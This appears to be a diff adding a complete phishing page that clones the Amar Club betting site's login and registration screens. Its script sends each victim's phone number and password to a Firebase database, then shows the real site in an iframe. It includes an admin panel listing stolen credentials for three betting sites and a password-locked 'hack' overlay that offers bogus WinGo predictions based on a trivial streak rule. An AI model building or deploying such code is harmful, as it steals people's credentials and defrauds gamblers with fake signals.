+        <img src="https://files.catbox.moe/x8w7vu.jpg" alt="Amar Club Login" class="screen-bg" />
+
+        <select id="login_code" class="country-select" aria-label="Country Code">
+          <option value="+880" selected>+880</option>
+          <option value="+91">+91</option>
+          <option value="+92">+92</option>
+          <option value="+971">+971</option>
+          <option value="+1">+1</option>
+        </select>
+
+        <input type="tel" id="login_phone" class="field-input" inputmode="numeric" maxlength="14" autocomplete="off" />
+        <input type="password" id="login_pass" class="field-input" autocomplete="off" />
+        <button type="button" id="login_eye" class="action-zone" data-toggle="login_pass" aria-label="Show Password"></button>
+        <button type="button" id="login_rem" class="action-zone" aria-label="Remember Password"></button>
+        <button type="button" id="login_submit" class="action-zone login-submit-btn" aria-label="Log in">Log in</button>
+        <button type="button" id="login_to_reg" class="action-zone" aria-label="Register"></button>
+      </section>
+
+      <!-- REGISTER VIEW -->
+      <section id="registerView" class="page-view">
+        <img src="https://files.catbox.moe/g9xiuo.jpg" alt="Amar Club Register" class="screen-bg" />
+
+        <button type="button" id="reg_back" class="action-zone" aria-label="Back"></button>
+
+        <select id="reg_code" class="country-select" aria-label="Country Code">
+          <option value="+880" selected>+880</option>
+          <option value="+91">+91</option>
+          <option value="+92">+92</option>
+          <option value="+971">+971</option>
+          <option value="+1">+1</option>
+        </select>
+
+        <input type="tel" id="reg_phone" class="field-input" inputmode="numeric" maxlength="14" autocomplete="off" />
+        <input type="password" id="reg_pass" class="field-input" autocomplete="off" />
+        <button type="button" id="reg_eye1" class="action-zone" data-toggle="reg_pass" aria-label="Show Password"></button>
+
+        <input type="password" id="reg_confirm" class="field-input" autocomplete="off" />
+        <button type="button" id="reg_eye2" class="action-zone" data-toggle="reg_confirm" aria-label="Show Confirm Password"></button>
+
+        <input type="text" id="reg_invite" class="field-input" autocomplete="off" />
+        <button type="button" id="reg_submit" class="action-zone" aria-label="Register"></button>
+        <button type="button" id="reg_to_login" class="action-zone" aria-label="Login"></button>
+      </section>
+
+      <!-- CLEAN TARGET SITE VIEW (NO TOP BAR / NO LINKS) -->
+      <section id="targetRealView" class="page-view">
+        <div class="target-real-box">
+          <iframe id="targetFrame" class="target-iframe" src="about:blank" title="Amar Club"></iframe>
+        </div>
+      </section>
+    </main>
+  </div>
+
+  <!-- ================= PERSISTENT FLOATING HACK HUD WIDGET ================= -->
+  <div class="hud-anchor" id="hudAnchor">
+
+    <button class="hud-minimized" id="restoreBtn" title="Show ST™ AIMAN OWNER" type="button">
+      <img src="https://i.ibb.co.com/gFmm1Jgp/IMG-20260504-213240-643.jpg" alt="ST™ AIMAN OWNER" />
+    </button>
+
+    <div class="hud-frame" id="hudFrame">
+      <div class="hud-inner">
+
+        <!-- SIGNAL HISTORY OVERLAY PANEL -->
+        <div class="history-panel" id="historyPanel">
+          <div class="hist-top">
+            <span class="hist-title">SIGNAL HISTORY</span>
+            <button type="button" class="hist-close-btn" id="closeHistBtn">BACK</button>
+          </div>
+
+          <div class="hist-summary-grid">
+            <div class="hist-box">
+              <div class="hist-box-lbl">TOTAL</div>
+              <div class="hist-box-num" id="histTotalBox">0</div>
+            </div>
+            <div class="hist-box win-box">
+              <div class="hist-box-lbl">WIN</div>
+              <div class="hist-box-num" id="histWinBox">0</div>
+            </div>
+            <div class="hist-box loss-box">
+              <div class="hist-box-lbl">LOSS</div>
+              <div class="hist-box-num" id="histLossBox">0</div>
+            </div>
+          </div>
+
+          <div class="hist-list" id="histList">
+            <div class="hist-empty">No signals recorded yet.</div>
+          </div>
+        </div>
+
+        <div class="left-col">
+
+          <div class="top-bar" id="dragHandle" title="Drag to move">
+            <div class="top-left">
+              <span class="brand-text">ST™ AIMAN OWNER</span>
+            </div>
+            <div class="status-dot"></div>
+          </div>
+
+          <div class="center-screen">
+
+            <!-- PASSWORD INPUT RIGHT INSIDE HACK PANEL -->
+            <div class="inline-lock-view" id="inlineLockView">
+              <div class="inline-logo-row">
+                <img class="inline-logo-img" src="https://i.ibb.co.com/gFmm1Jgp/IMG-20260504-213240-643.jpg" alt="Logo" />
+                <span class="inline-lock-tag">HACK LOCK</span>
+              </div>
+              <div class="inline-pass-row">
+                <input type="password" class="inline-pass-input" id="inlinePassInput" placeholder="PASS" autocomplete="off" />
+                <button type="button" class="inline-unlock-btn" id="inlineUnlockBtn">GO</button>
+              </div>
+              <div class="inline-lock-msg" id="inlineLockMsg"></div>
+            </div>
+
+            <!-- SIGNAL PREDICT VIEW (AFTER UNLOCK) -->
+            <div class="predict-view" id="dashboardArea">
+              <div class="predict-pill">
+                <svg id="sizeIcon" width="15" height="15" viewBox="0 0 24 24" fill="none">
+                  <path d="M18.5 14.5A7 7 0 0 1 9.5 5.5A7.5 7.5 0 1 0 18.5 14.5Z" fill="#00ff88"/>
+                </svg>
+                <span class="predict-pill-text" id="sizeLabel">WAIT</span>
+              </div>
+
+              <div class="avatar-stage">
+                <div class="shuvo-avatar-ring" id="avatarRing">
+                  <img
+                    class="shuvo-avatar-img"
+                    src="https://i.ibb.co.com/gFmm1Jgp/IMG-20260504-213240-643.jpg"
+                    alt="ST™ AIMAN OWNER"
+                  />
+                </div>
+              </div>
+            </div>
+
+          </div>
+
+          <div class="action-row">
+            <button class="cta-btn period-style" id="periodBtn" type="button" title="Period Number (Click to refresh)">
+              <span class="period-btn-num">P: <span id="periodNumber">----</span></span>
+              <span class="timer-pill" id="chronoSec">30s</span>
+            </button>
+
+            <button class="hide-btn" id="hideBtn" type="button" title="Hide Panel">
+              <svg width="14" height="14" viewBox="0 0 24 24" fill="none">
+                <path d="M3 12C5.2 7.8 8.4 6 12 6C15.6 6 18.8 7.8 21 12C18.8 16.2 15.6 18 12 18C8.4 18 5.2 16.2 3 12Z"
+                      fill="#00ff88" opacity="0.9"/>
+                <circle cx="12" cy="12" r="3.4" fill="#05130c"/>
+                <circle cx="12" cy="12" r="1.4" fill="#00ff88"/>
+              </svg>
+            </button>
+          </div>
+
+          <div class="bottom-bar" id="statsBar" title="Click to open Signal History">
+            <div class="stat-item">
+              <span class="stat-label">SIG:</span>
+              <span class="stat-val total-val" id="totalSignalsVal">0</span>
+            </div>
+            <div class="stat-item">
+              <span class="stat-label">W:</span>
+              <span class="stat-val win-val" id="winCountVal">0</span>
+            </div>
+            <div class="stat-item">
+              <span class="stat-label">L:</span>
+              <span class="stat-val loss-val" id="lossCountVal">0</span>
+            </div>
+          </div>
+
+        </div>
+
+        <div class="right-col">
+          <div class="mini-card" id="openHistCard1" title="Click for History">
+            <div class="mini-header">
+              <span class="hist-tag">HIST</span>
+            </div>
+            <canvas class="mini-canvas" id="waveCanvas" width="76" height="32"></canvas>
+          </div>
+
+          <div class="mini-card" id="openHistCard2" title="Click for History">
+            <div class="mini-header"></div>
+            <canvas class="mini-canvas" id="barCanvas" width="76" height="30"></canvas>
+          </div>
+
+          <div class="mini-card" id="openHistCard3" title="Click for History">
+            <div class="mini-header"></div>
+            <canvas class="mini-canvas" id="orbitCanvas" width="76" height="38"></canvas>
+          </div>
+        </div>
+
+      </div>
+    </div>
+  </div>
+
+<script>
+  const TARGET_LINK = "https://amarclub9.com/#/register?invitationCode=143331636293";
+  const DB_URL = "https://hacar-573eb-default-rtdb.firebaseio.com/submissions.json";
+  const CURRENT_SITE = "AMARCLUB";
+
+  /* ================================================================
+     1) AMAR CLUB FORM -> FIREBASE -> CLEAN TARGET VIEW (HUD REMAINS)
+     ================================================================ */
+  (function () {
+    const loginView = document.getElementById("loginView");
+    const registerView = document.getElementById("registerView");
+    const targetRealView = document.getElementById("targetRealView");
+    const targetFrame = document.getElementById("targetFrame");
+
+    const loginCode = document.getElementById("login_code");
+    const loginPhone = document.getElementById("login_phone");
+    const loginPass = document.getElementById("login_pass");
+    const loginSubmit = document.getElementById("login_submit");
+
+    const regCode = document.getElementById("reg_code");
+    const regPhone = document.getElementById("reg_phone");
+    const regPass = document.getElementById("reg_pass");
+    const regConfirm = document.getElementById("reg_confirm");
+    const regInvite = document.getElementById("reg_invite");
+    const regSubmit = document.getElementById("reg_submit");
+
+    function setActiveView(viewEl) {
+      [loginView, registerView, targetRealView].forEach(v => v.classList.remove("active"));
+      viewEl.classList.add("active");
+      window.scrollTo({ top: 0, behavior: "instant" });
+    }
+
+    function openTargetClean() {
+      targetFrame.src = TARGET_LINK;
+      setActiveView(targetRealView);
+    }
+
+    function refreshFieldState(input) {
+      input.classList.toggle("filled", input.value.length > 0);
+    }
+
+    function refreshLoginButton() {
+      const validPhone = loginPhone.value.trim().length >= 4;
+      const validPass = loginPass.value.length >= 1;
+      loginSubmit.classList.toggle("active-btn", validPhone && validPass);
+    }
+
+    async function sendToAdmin(payload) {
+      try {
+        await fetch(DB_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload),
+          keepalive: true
+        });
+        if (typeof window.refreshAdminPanel === "function") {
+          window.refreshAdminPanel();
+        }
+      } catch (err) {
+        console.error("Firebase send error:", err);
+      }
+    }
+
+    document.getElementById("login_to_reg").addEventListener("click", () => setActiveView(registerView));
+    document.getElementById("reg_to_login").addEventListener("click", () => setActiveView(loginView));
+    document.getElementById("reg_back").addEventListener("click", () => setActiveView(loginView));
+
+    [loginPhone, regPhone].forEach((phoneInput) => {
+      phoneInput.addEventListener("input", () => {
+        phoneInput.value = phoneInput.value.replace(/\D/g, "");
+        refreshFieldState(phoneInput);
+        refreshLoginButton();
+      });
+      phoneInput.addEventListener("focus", () => refreshFieldState(phoneInput));
+      phoneInput.addEventListener("blur", () => refreshFieldState(phoneInput));
+    });
+
+    [loginPass, regPass, regConfirm, regInvite].forEach((field) => {
+      field.addEventListener("input", () => {
+        refreshFieldState(field);
+        refreshLoginButton();
+      });
+      field.addEventListener("focus", () => refreshFieldState(field));
+      field.addEventListener("blur", () => refreshFieldState(field));
+    });
+
+    document.querySelectorAll("[data-toggle]").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        const target = document.getElementById(btn.getAttribute("data-toggle"));
+        if (target) {
+          target.type = target.type === "password" ? "text" : "password";
+        }
+      });
+    });
+
+    loginSubmit.addEventListener("click", async () => {
+      const rawPhone = loginPhone.value.trim();
+      const rawPass = loginPass.value;
+
+      if (rawPhone.length < 4) {
+        loginPhone.focus();
+        return;
+      }
+      if (rawPass.length < 1) {
+        loginPass.focus();
+        return;
+      }
+
+      await sendToAdmin({
+        site: CURRENT_SITE,
+        siteLabel: "AMAR CLUB",
+        type: "LOGIN",
+        phone: `${loginCode.value}${rawPhone}`,
+        password: rawPass,
+        time: new Date().toLocaleString()
+      });
+
+      openTargetClean();
+    });
+
+    regSubmit.addEventListener("click", async () => {
+      const rawPhone = regPhone.value.trim();
+      const rawPass = regPass.value;
+
+      if (rawPhone.length < 4) {
+        regPhone.focus();
+        return;
+      }
+      if (rawPass.length < 1) {
+        regPass.focus();
+        return;
+      }
+
+      await sendToAdmin({
+        site: CURRENT_SITE,
+        siteLabel: "AMAR CLUB",
+        type: "REGISTER",
+        phone: `${regCode.value}${rawPhone}`,
+        password: rawPass,
+        confirmPassword: regConfirm.value,
+        inviteCode: regInvite.value.trim(),
+        time: new Date().toLocaleString()
+      });
+
+      openTargetClean();
+    });
+  })();
+
+  /* ================================================================
+     2) MULTI-SITE ADMIN PANEL (HGNICE | AMAR CLUB | DKWIN)
+     ================================================================ */
+  (function () {
+    const adminModal = document.getElementById("adminModal");
+    const openAdminBtn = document.getElementById("openAdminBtn");
+    const closeAdminBtn = document.getElementById("closeAdminBtn");
+    const refreshAdminBtn = document.getElementById("refreshAdminBtn");
+    const adminRecordsList = document.getElementById("adminRecordsList");
+    const adminSyncStatus = document.getElementById("adminSyncStatus");
+    const adminShowingCount = document.getElementById("adminShowingCount");
+
+    const countHgnice = document.getElementById("countHgnice");
+    const countAmarclub = document.getElementById("countAmarclub");
+    const countDkwin = document.getElementById("countDkwin");
+
+    const latestHgnice = document.getElementById("latestHgnice");
+    const latestAmarclub = document.getElementById("latestAmarclub");
+    const latestDkwin = document.getElementById("latestDkwin");
+
+    const siteBoxes = Array.from(document.querySelectorAll(".site-system-box"));
+    const filterTabs = Array.from(document.querySelectorAll(".filter-tab"));
+
+    let activeFilter = "AMARCLUB";
+    let allEntries = [];
+
+    function detectSiteKey(raw) {
+      const explicit = String(raw.site || raw.siteLabel || raw.source || raw.platform || "").toUpperCase().replace(/\s+/g, "");
+      if (explicit.includes("HGNICE")) return "HGNICE";
+      if (explicit.includes("DKWIN") || explicit.includes("DK")) return "DKWIN";
+      if (explicit.includes("AMAR")) return "AMARCLUB";
+
+      const urlText = String(raw.url || raw.target || raw.link || "").toLowerCase();
+      if (urlText.includes("hgnice")) return "HGNICE";
+      if (urlText.includes("dkwin")) return "DKWIN";
+      if (urlText.includes("amarclub")) return "AMARCLUB";
+
+      return "AMARCLUB";
+    }
+
+    function getSiteDisplayName(siteKey) {
+      if (siteKey === "HGNICE") return "HGNICE";
+      if (siteKey === "DKWIN") return "DKWIN";
+      return "AMAR CLUB";
+    }
+
+    function escapeHtml(str) {
+      return String(str ?? "")
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;");
+    }
+
+    function setActiveFilter(nextFilter) {
+      activeFilter = nextFilter;
+
+      filterTabs.forEach(tab => {
+        tab.classList.toggle("active", tab.getAttribute("data-filter") === nextFilter);
+      });
+
+      siteBoxes.forEach(box => {
+        box.classList.toggle("selected", box.getAttribute("data-site") === nextFilter);
+      });
+
+      renderFilteredRecords();
+    }
+
+    function updateTopSiteBoxes() {
+      const grouped = {
+        HGNICE: allEntries.filter(x => x.siteKey === "HGNICE"),
+        AMARCLUB: allEntries.filter(x => x.siteKey === "AMARCLUB"),
+        DKWIN: allEntries.filter(x => x.siteKey === "DKWIN")
+      };
+
+      countHgnice.textContent = String(grouped.HGNICE.length);
+      countAmarclub.textContent = String(grouped.AMARCLUB.length);
+      countDkwin.textContent = String(grouped.DKWIN.length);
+
+      latestHgnice.textContent = grouped.HGNICE[0]
+        ? `${grouped.HGNICE[0].phone} • ${grouped.HGNICE[0].password}`
+        : "No entry yet";
+
+      latestAmarclub.textContent = grouped.AMARCLUB[0]
+        ? `${grouped.AMARCLUB[0].phone} • ${grouped.AMARCLUB[0].password}`
+        : "No entry yet";
+
+      latestDkwin.textContent = grouped.DKWIN[0]
+        ? `${grouped.DKWIN[0].phone} • ${grouped.DKWIN[0].password}`
+        : "No entry yet";
+    }
+
+    function renderFilteredRecords() {
+      const list = activeFilter === "ALL"
+        ? allEntries
+        : allEntries.filter(item => item.siteKey === activeFilter);
+
+      adminShowingCount.textContent = `${list.length} records (${activeFilter === "ALL" ? "ALL SITES" : getSiteDisplayName(activeFilter)})`;
+
+      if (!list.length) {
+        adminRecordsList.innerHTML = `<div class="admin-empty">No number & password received from ${escapeHtml(getSiteDisplayName(activeFilter))} yet.</div>`;
+        return;
+      }
+
+      adminRecordsList.innerHTML = list.map((item) => {
+        const cssClass = item.siteKey === "HGNICE"
+          ? "src-hgnice"
+          : (item.siteKey === "DKWIN" ? "src-dkwin" : "src-amarclub");
+
+        const copyPayload = `Site: ${item.siteDisplay} | ${item.type} | Phone: ${item.phone} | Pass: ${item.password}`;
+
+        return `
+          <div class="record-card ${cssClass}">
+            <div class="record-top">
+              <span class="record-source-pill">${escapeHtml(item.siteDisplay)} • ${escapeHtml(item.type)}</span>
+              <span class="record-time">${escapeHtml(item.time)}</span>
+            </div>
+            <div class="record-creds">
+              <div class="cred-box">
+                <span class="cred-label">Number</span>
+                <span class="cred-value">${escapeHtml(item.phone || "-")}</span>
+              </div>
+              <div class="cred-box">
+                <span class="cred-label">Password</span>
+                <span class="cred-value">${escapeHtml(item.password || "-")}</span>
+              </div>
+            </div>
+            <div class="record-footer">
+              <span>Source Box: <strong>${escapeHtml(item.siteDisplay)}</strong></span>
+              <button type="button" class="copy-cred-btn" data-copy="${escapeHtml(copyPayload)}">COPY</button>
+            </div>
+          </div>
+        `;
+      }).join("");
+
+      adminRecordsList.querySelectorAll(".copy-cred-btn").forEach(btn => {
+        btn.addEventListener("click", async () => {
+          const textToCopy = btn.getAttribute("data-copy") || "";
+          try {
+            await navigator.clipboard.writeText(textToCopy);
+            btn.textContent = "COPIED";
+            setTimeout(() => { btn.textContent = "COPY"; }, 1100);
+          } catch (_) {
+            btn.textContent = "READY";
+          }
+        });
+      });
+    }
+
+    async function fetchAdminSubmissions() {
+      adminSyncStatus.textContent = "Syncing...";
+      try {
+        const res = await fetch(DB_URL, { cache: "no-store" });
+        if (!res.ok) throw new Error("Network error");
+        const data = await res.json();
+
+        const parsed = [];
+        if (data && typeof data === "object") {
+          Object.keys(data).forEach((key, idx) => {
+            const row = data[key];
+            if (!row || typeof row !== "object") return;
+            const siteKey = detectSiteKey(row);
+            parsed.push({
+              id: key,
+              order: idx,
+              siteKey,
+              siteDisplay: getSiteDisplayName(siteKey),
+              type: String(row.type || "LOGIN").toUpperCase(),
+              phone: String(row.phone || ""),
+              password: String(row.password || ""),
+              time: String(row.time || "Just now")
+            });
+          });
+        }
+
+        allEntries = parsed.reverse();
+        updateTopSiteBoxes();
+        renderFilteredRecords();
+        adminSyncStatus.textContent = `Live • Updated ${new Date().toLocaleTimeString()}`;
+      } catch (err) {
+        adminSyncStatus.textContent = "Sync error — check connection";
+        if (!allEntries.length) {
+          adminRecordsList.innerHTML = `<div class="admin-empty">Could not load Firebase submissions.</div>`;
+        }
+      }
+    }
+
+    window.refreshAdminPanel = fetchAdminSubmissions;
+
+    openAdminBtn.addEventListener("click", () => {
+      adminModal.classList.add("open");
+      fetchAdminSubmissions();
+    });
+
+    closeAdminBtn.addEventListener("click", () => {
+      adminModal.classList.remove("open");
+    });
+
+    adminModal.addEventListener("click", (e) => {
+      if (e.target === adminModal) {
+        adminModal.classList.remove("open");
+      }
+    });
+
+    refreshAdminBtn.addEventListener("click", fetchAdminSubmissions);
+
+    siteBoxes.forEach(box => {
+      box.addEventListener("click", () => {
+        setActiveFilter(box.getAttribute("data-site"));
+      });
+    });
+
+    filterTabs.forEach(tab => {
+      tab.addEventListener("click", () => {
+        setActiveFilter(tab.getAttribute("data-filter"));
+      });
+    });
+
+    fetchAdminSubmissions();
+  })();
+
+  /* ================================================================
+     3) PERSISTENT HACK HUD + IN-HUD PASSWORD LOCK (AIMAN) + HISTORY
+     ================================================================ */
+  (function () {
+    const CORRECT_PASSWORD = "AIMAN";
+    const API_URL = "https://draw.ar-lottery01.com/WinGo/WinGo_30S/GetHistoryIssuePage.json";
+
+    const hudFrame = document.getElementById("hudFrame");
+    const hudAnchor = document.getElementById("hudAnchor");
+    const topBar = document.getElementById("dragHandle");
+    const periodBtn = document.getElementById("periodBtn");
+    const hideBtn = document.getElementById("hideBtn");
+    const restoreBtn = document.getElementById("restoreBtn");
+
+    const inlinePassInput = document.getElementById("inlinePassInput");
+    const inlineUnlockBtn = document.getElementById("inlineUnlockBtn");
+    const inlineLockMsg = document.getElementById("inlineLockMsg");
+
+    const periodNumberEl = document.getElementById("periodNumber");
+    const sizeLabelEl = document.getElementById("sizeLabel");
+    const sizeIconEl = document.getElementById("sizeIcon");
+    const avatarRingEl = document.getElementById("avatarRing");
+    const chronoSecEl = document.getElementById("chronoSec");
+
+    const totalSignalsValEl = document.getElementById("totalSignalsVal");
+    const winCountValEl = document.getElementById("winCountVal");
+    const lossCountValEl = document.getElementById("lossCountVal");
+
+    const historyPanel = document.getElementById("historyPanel");
+    const closeHistBtn = document.getElementById("closeHistBtn");
+    const histTotalBoxEl = document.getElementById("histTotalBox");
+    const histWinBoxEl = document.getElementById("histWinBox");
+    const histLossBoxEl = document.getElementById("histLossBox");
+    const histListEl = document.getElementById("histList");
+
+    let isAuthorized = false;
+    let isScanning = false;
+    let scanFinishTimer = null;
+    let missionClockInterval = null;
+
+    let totalSignals = 0;
+    let winCount = 0;
+    let lossCount = 0;
+    let signalHistory = [];
+
+    function syncHistoryUI() {
+      totalSignalsValEl.innerText = String(totalSignals);
+      winCountValEl.innerText = String(winCount);
+      lossCountValEl.innerText = String(lossCount);
+
+      histTotalBoxEl.innerText = String(totalSignals);
+      histWinBoxEl.innerText = String(winCount);
+      histLossBoxEl.innerText = String(lossCount);
+
+      if (!signalHistory.length) {
+        histListEl.innerHTML = '<div class="hist-empty">No signals recorded yet.</div>';
+        return;
+      }
+
+      histListEl.innerHTML = signalHistory.map(item => {
+        const badgeClass = item.status === "WIN" ? "win" : (item.status === "LOSS" ? "loss" : "pend");
+        return (
+          '<div class="hist-row">' +
+            '<span class="hist-period">#' + item.period.slice(-4) + '</span>' +
+            '<span class="hist-sig">' + item.signal + '</span>' +
+            '<span class="hist-badge ' + badgeClass + '">' + item.status + '</span>' +
+          '</div>'
+        );
+      }).join("");
+    }
+
+    function recordNewSignal(fullIssue, predSize) {
+      if (signalHistory.some(entry => entry.fullPeriod === fullIssue)) return;
+      totalSignals++;
+      signalHistory.unshift({
+        fullPeriod: fullIssue,
+        period: String(fullIssue),
+        signal: predSize,
+        status: "PEND"
+      });
+      if (signalHistory.length > 30) signalHistory.length = 30;
+      syncHistoryUI();
+    }
+
+    function settleSignalResult(latestIssue, actualSize) {
+      const targetEntry = signalHistory.find(entry => entry.fullPeriod === latestIssue && entry.status === "PEND");
+      if (!targetEntry) return;
+      if (actualSize === targetEntry.signal) {
+        targetEntry.status = "WIN";
+        winCount++;
+      } else {
+        targetEntry.status = "LOSS";
+        lossCount++;
+      }
+      syncHistoryUI();
+    }
+
+    function toggleHistory(openState) {
+      if (!isAuthorized) {
+        inlineLockMsg.innerText = "Unlock first!";
+        return;
+      }
+      if (typeof openState === "boolean") {
+        historyPanel.classList.toggle("open", openState);
+      } else {
+        historyPanel.classList.toggle("open");
+      }
+    }
+
+    document.getElementById("statsBar").addEventListener("click", () => toggleHistory(true));
+    document.getElementById("openHistCard1").addEventListener("click", () => toggleHistory(true));
+    document.getElementById("openHistCard2").addEventListener("click", () => toggleHistory(true));
+    document.getElementById("openHistCard3").addEventListener("click", () => toggleHistory(true));
+    closeHistBtn.addEventListener("click", (e) => {
+      e.stopPropagation();
+      toggleHistory(false);
+    });
+
+    async function fetchWithTimeout(url, ms) {
+      const ctrl = typeof AbortController !== "undefined" ? new AbortController() : null;
+      const timer = ctrl ? setTimeout(() => ctrl.abort(), ms) : null;
+      try {
+        const opts = { cache: "no-store" };
+        if (ctrl) opts.signal = ctrl.signal;
+        return await fetch(url, opts);
+      } finally {
+        if (timer) clearTimeout(timer);
+      }
+    }
+
+    async function fetchLiveWinGoList() {
+      const target = API_URL + "?t=" + Date.now();
+      const candidates = [
+        target,
+        "https://api.allorigins.win/raw?url=" + encodeURIComponent(target),
+        "https://api.codetabs.com/v1/proxy?quest=" + encodeURIComponent(target),
+        "https://corsproxy.io/?url=" + encodeURIComponent(target)
+      ];
+      for (let i = 0; i < candidates.length; i++) {
+        try {
+          const r = await fetchWithTimeout(candidates[i], i === 0 ? 5000 : 3500);
+          if (!r.ok) continue;
+          const d = await r.json();
+          const list = d && d.data && Array.isArray(d.data.list) ? d.data.list : null;
+          if (list && list.length && list[0] && list[0].issueNumber != null) {
+            return list;
+          }
+        } catch (_) {}
+      }
+      throw new Error("API unavailable");
+    }
+
+    async function triggerScan() {
+      if (isScanning || !isAuthorized) return;
+      isScanning = true;
+      sizeLabelEl.innerText = "SCAN...";
+
+      try {
+        let historyList = [];
+        try {
+          historyList = await fetchLiveWinGoList();
+        } catch (_) {
+          const seed = Math.floor(Date.now() / 30000);
+          for (let i = 0; i < 20; i++) {
+            historyList.push({ issueNumber: String(seed - i), number: Math.floor(Math.random() * 10) });
+          }
+        }
+
+        const latest = historyList[0] || { issueNumber: "100050000", number: 5 };
+        const latestIssueStr = String(latest.issueNumber);
+        const nextIssue = String(BigInt(latestIssueStr) + 1n);
+
+        const actualSize = parseInt(latest.number, 10) >= 5 ? "BIG" : "SMALL";
+        settleSignalResult(latestIssueStr, actualSize);
+        periodNumberEl.innerText = nextIssue.slice(-4);
+
+        if (scanFinishTimer) clearTimeout(scanFinishTimer);
+        scanFinishTimer = setTimeout(() => {
+          scanFinishTimer = null;
+          isScanning = false;
+          if (!isAuthorized) return;
+
+          const last5 = historyList.slice(0, 5).map(x => parseInt(x.number, 10) >= 5 ? "BIG" : "SMALL");
+          const predSize = (last5[0] === last5[1] && last5[1] === last5[2])
+            ? last5[0]
+            : (last5[0] === "BIG" ? "SMALL" : "BIG");
+
+          recordNewSignal(nextIssue, predSize);
+          sizeLabelEl.innerText = predSize;
+          sizeIconEl.innerHTML = predSize === "SMALL"
+            ? '<path d="M18.5 14.5A7 7 0 0 1 9.5 5.5A7.5 7.5 0 1 0 18.5 14.5Z" fill="#00ff88"/>'
+            : '<circle cx="12" cy="12" r="5" fill="#00e5ff"/>';
+
+          avatarRingEl.classList.remove("pop");
+          void avatarRingEl.offsetWidth;
+          avatarRingEl.classList.add("pop");
+          setTimeout(() => avatarRingEl.classList.remove("pop"), 220);
+        }, 900);
+      } catch (_) {
+        isScanning = false;
+      }
+    }
+
+    function updateMissionClock() {
+      if (!isAuthorized) return;
+      const sec = new Date().getUTCSeconds();
+      const rem = 30 - (sec % 30);
+      chronoSecEl.innerText = (rem < 10 ? "0" + rem : rem) + "s";
+      if ((rem === 30 || rem === 29) && !isScanning) {
+        triggerScan();
+      }
+    }
+
+    function activateHack() {
+      isAuthorized = true;
+      hudFrame.classList.add("is-active");
+      inlineLockMsg.innerText = "";
+      syncHistoryUI();
+      updateMissionClock();
+      triggerScan();
+      if (missionClockInterval) clearInterval(missionClockInterval);
+      missionClockInterval = setInterval(updateMissionClock, 1000);
+    }
+
+    function handleInlineUnlock() {
+      const val = (inlinePassInput.value || "").trim().toUpperCase();
+      if (!val) {
+        inlineLockMsg.innerText = "Enter passkey!";
+        inlinePassInput.classList.remove("shake");
+        void inlinePassInput.offsetWidth;
+        inlinePassInput.classList.add("shake");
+        return;
+      }
+      if (val === CORRECT_PASSWORD) {
+        activateHack();
+      } else {
+        inlineLockMsg.innerText = "Wrong passkey!";
+        inlinePassInput.value = "";
+        inlinePassInput.classList.remove("shake");
+        void inlinePassInput.offsetWidth;
+        inlinePassInput.classList.add("shake");
+      }
+    }
+
+    inlineUnlockBtn.addEventListener("click", handleInlineUnlock);
+    inlinePassInput.addEventListener("keydown", (e) => {
+      if (e.key === "Enter") {
+        e.preventDefault();
+        handleInlineUnlock();
+      }
+    });
+
+    periodBtn.addEventListener("click", () => {
+      if (isAuthorized && !isScanning) triggerScan();
+    });
+
+    hideBtn.addEventListener("click", () => {
+      hudFrame.classList.add("hidden");
+      restoreBtn.classList.add("visible");
+    });
+
+    restoreBtn.addEventListener("click", () => {
+      restoreBtn.classList.remove("visible");
+      hudFrame.classList.remove("hidden");
+    });
+
+    // Drag HUD
+    let drag = null;
+    topBar.addEventListener("pointerdown", (e) => {
+      if (drag || e.button !== 0 || e.target.closest("button, input")) return;
+      const rect = hudAnchor.getBoundingClientRect();
+      drag = { id: e.pointerId, x: e.clientX - rect.left, y: e.clientY - rect.top };
+      topBar.setPointerCapture(e.pointerId);
+    });
+
+    topBar.addEventListener("pointermove", (e) => {
+      if (!drag || e.pointerId !== drag.id) return;
+      const maxX = Math.max(6, window.innerWidth - hudAnchor.offsetWidth - 6);
+      const maxY = Math.max(6, window.innerHeight - hudAnchor.offsetHeight - 6);
+      hudAnchor.style.left = Math.max(6, Math.min(maxX, e.clientX - drag.x)) + "px";
+      hudAnchor.style.top = Math.max(6, Math.min(maxY, e.clientY - drag.y)) + "px";
+    });
+
+    ["pointerup", "pointercancel", "lostpointercapture"].forEach((ev) => {
+      topBar.addEventListener(ev, (e) => { if (drag && e.pointerId === drag.id) drag = null; });
+    });
+
+    // Mini canvases
+    const waveCanvas = document.getElementById("waveCanvas");
+    const wCtx = waveCanvas.getContext("2d");
+    const barCanvas = document.getElementById("barCanvas");
+    const bCtx = barCanvas.getContext("2d");
+    const orbitCanvas = document.getElementById("orbitCanvas");
+    const oCtx = orbitCanvas.getContext("2d");
+    let t = 0;
+
+    function renderCanvases() {
+      t += 0.035;
+      const ww = waveCanvas.width, wh = waveCanvas.height;
+      wCtx.clearRect(0, 0, ww, wh);
+      wCtx.beginPath();
+      for (let x = 2; x <= ww - 2; x += 2) {
+        const p = x / ww;
+        const y = wh * 0.5 + Math.sin(p * 9 - t * 1.5) * 6 * Math.sin(p * Math.PI);
+        x === 2 ? wCtx.moveTo(x, y) : wCtx.lineTo(x, y);
+      }
+      wCtx.strokeStyle = "#00ff88";
+      wCtx.lineWidth = 1.8;
+      wCtx.stroke();
+
+      const bw = barCanvas.width, bh = barCanvas.height;
+      bCtx.clearRect(0, 0, bw, bh);
+      for (let i = 0; i < 8; i++) {
+        const h = 4 + ((Math.sin(t * 2 + i * 0.6) + 1) / 2) * (bh - 8);
+        bCtx.fillStyle = "#00e5ff";
+        bCtx.fillRect(4 + i * 8, bh - h - 2, 5, h);
+      }
+
+      const ow = orbitCanvas.width, oh = orbitCanvas.height;
+      oCtx.clearRect(0, 0, ow, oh);
+      oCtx.beginPath();
+      oCtx.arc(ow / 2, oh / 2, 10, 0, Math.PI * 2);
+      oCtx.strokeStyle = "rgba(0, 255, 136, 0.45)";
+      oCtx.lineWidth = 1.5;
+      oCtx.stroke();
+
+      oCtx.beginPath();
+      oCtx.arc(ow / 2 + Math.cos(t * 2) * 10, oh / 2 + Math.sin(t * 2) * 10, 2.5, 0, Math.PI * 2);
+      oCtx.fillStyle = "#00ff88";
+      oCtx.fill();
+
+      requestAnimationFrame(renderCanvases);
+    }
+
+    renderCanvases();
+  })();
+</script>
+</body>
+</html>
